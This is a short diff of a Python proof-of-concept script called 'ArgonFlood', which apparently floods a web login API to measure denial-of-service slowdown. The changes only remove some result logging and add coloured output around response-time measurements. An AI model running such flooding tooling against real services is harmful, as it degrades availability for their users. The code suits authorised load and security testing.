@@ -128,14 +128,6 @@ def Argon_Flood():
     stop_event.set()           # corta el watcher YA
     argon.success(f"\033[92mArgonFlood PoC finished ({total:.2f}s for {N} requests)\033[0m")  # cierra el spinner YA
 
-    for res in results[:10]:
-        if isinstance(res, Exception):
-            log.info(f"Error: {res}")
-        else:
-            status, elapsed = res  # type: ignore
-            log.info(f"Status Code: {status}")
-            log.info(f"Elapsed Time: {elapsed:.2f}s")
-
   def User_Stats():
     argon_session = requests.Session()
     argon_session.post(f"http://{URL}:8080/api/login", json={"email": "ArgonFloodUser@ArgonFlood.com", "password": ADMIN_PASS})
@@ -144,7 +136,7 @@ def Argon_Flood():
         r = argon_session.get(f"http://{URL}:8080/api/me")
         elapsed = r.elapsed.total_seconds()
         if elapsed >= 1:
-          log.success(f"User Response Time Stats: {r.elapsed.total_seconds():.4f}s")
+          log.success(f"User Response Time Stats: \033[92m{r.elapsed.total_seconds():.4f}s\033[0m")
         else:
           log.info(f"User Response Time Stats: {r.elapsed.total_seconds():.4f}s")
       except requests.RequestException as e:
